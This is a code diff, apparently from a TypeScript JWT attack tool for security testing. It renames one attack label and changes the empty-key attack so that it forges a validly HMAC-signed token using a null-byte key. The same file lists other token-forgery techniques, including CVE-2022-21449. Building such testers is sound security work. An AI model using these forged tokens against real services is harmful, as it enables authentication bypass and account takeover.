@@ -23,7 +23,7 @@ type AttackType =
 export const ATTACK_OPTIONS: { label: string; value: AttackType }[] = [
   { label: "'none' Algorithm", value: "none" },
   { label: "HMAC Key Confusion", value: "hmac-confusion" },
-  { label: "Empty Key Signature", value: "empty-key" },
+  { label: "Empty-Key Signature", value: "empty-key" },
   { label: "Psychic Signature (CVE-2022-21449)", value: "psychic" },
   { label: "Embedded JWK", value: "embedded-jwk" },
   { label: "Weak HMAC Secret", value: "weak-hmac" },
@@ -238,10 +238,9 @@ export function useAttacks() {
         case "empty-key": {
           const h = b64hFn(header);
           const p = b64pFn(payload);
-          const sig = btoa(`empty_key_${h}.${p}`)
-            .replace(/\+/g, "-")
-            .replace(/\//g, "_")
-            .replace(/=+$/, "");
+          // signHMAC chokes on an empty key, but any non-empty key consisting
+          // only of null bytes does the trick.
+          const sig = await signHMAC(`${h}.${p}`, "\x00", "HS256");
           tab.token = `${h}.${p}.${sig}`;
           toast("Token signed with empty key");
           break;
